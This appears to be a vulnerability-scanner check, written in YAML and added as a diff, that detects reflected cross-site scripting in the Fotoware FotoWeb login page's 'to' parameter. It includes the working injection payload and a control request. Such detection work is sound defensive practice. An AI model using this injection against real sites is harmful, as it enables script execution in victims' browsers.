@@ -1,0 +1,107 @@
+# Fotoware FotoWeb login page to parameter reflected cross-site scripting (no CVE)
+#
+# The login view of FotoWeb writes the to parameter into an inline script string without escaping the quote, so a value
+# that closes the string can inject script statements.
+#
+# Detection (QoD 75, read-only): for each of "" and /fotoweb, GET <dir>/views/login?to=/fotoweb/";} else { alert(<token>);
+# } if (inIframe()) { var relleno=", where <token> is random. The reply must be a 200 that carries "alert(<token>);"
+# together with "Log in to FotoWeb" and ">Password". Control: the same value sent to a random absent view of the same
+# directory must not be reflected, so echo servers that reflect every request are not reported (fail-closed). Only a
+# harmless alert call is injected; nothing is stored.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_fotoware_fotoweb_xss_vuln.nasl (GPL-2.0-only)
+# (the NVT body is the source of this check); improvement: random marker and an absent-view reflection control.
+uid: d7c4e921-3b58-4a06-8f1e-5c9a2b6d0e74
+name: "Fotoware FotoWeb login page to parameter reflected cross-site scripting"
+description: |
+  The login view of Fotoware FotoWeb returns the to parameter inside an inline script string without escaping the quote,
+  which allows script injection into the page of a user who follows a crafted link.
+
+  This check requests the login view with a to value that closes the string and injects a statement carrying a random
+  marker, and reports the application when the 200 reply, which shows the FotoWeb login form, carries that statement.
+  The same value sent to a random absent view must not be reflected. Nothing is stored on the target.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [fotoweb, xss, reflected]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.fotoware.com/"
+  # OpenVAS/Greenbone NASL 2016/gb_fotoware_fotoweb_xss_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ tok: "nx" + rand_hex(6), ctl: "nx" + rand_hex(6) }
+    store_as: g
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+    loop:
+      var: item
+      over:
+        - dir: ""
+        - dir: /fotoweb
+
+  - id: probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{item.dir}}/views/login?to=/fotoweb/%22;}%20else%20{%20alert%28{{g.tok}}%29;%20}%20if%20%28inIframe%28%29%29%20{%20var%20relleno=%22"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: probe
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(probe.body) == "string" { probe.body } else { "" };
+      let mark = "alert(" + g.tok + ");";
+      #{ ok: probe.status == 200 && b.contains(mark) && b.contains("Log in to FotoWeb") && b.contains(">Password") }
+    store_as: m
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{item.dir}}/views/{{g.ctl}}?to=/fotoweb/%22;}%20else%20{%20alert%28{{g.tok}}%29;%20}%20if%20%28inIframe%28%29%29%20{%20var%20relleno=%22"
+    condition: "m.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      let mark = "alert(" + g.tok + ");";
+      #{ ok: m.ok && ctl.status > 0 && !b.contains(mark) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "FotoWeb reflected cross-site scripting: {{item.dir}}/views/login"
+        description: "the FotoWeb login view returned the to parameter with an injected script statement, while the same value sent to a random absent view was not reflected."
+        remediation: "Update FotoWeb to a release that escapes the to parameter."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{item.dir}}/views/login with a marker statement in to on port {{port}} returned the statement; a random absent view did not reflect it"
+      stop: true
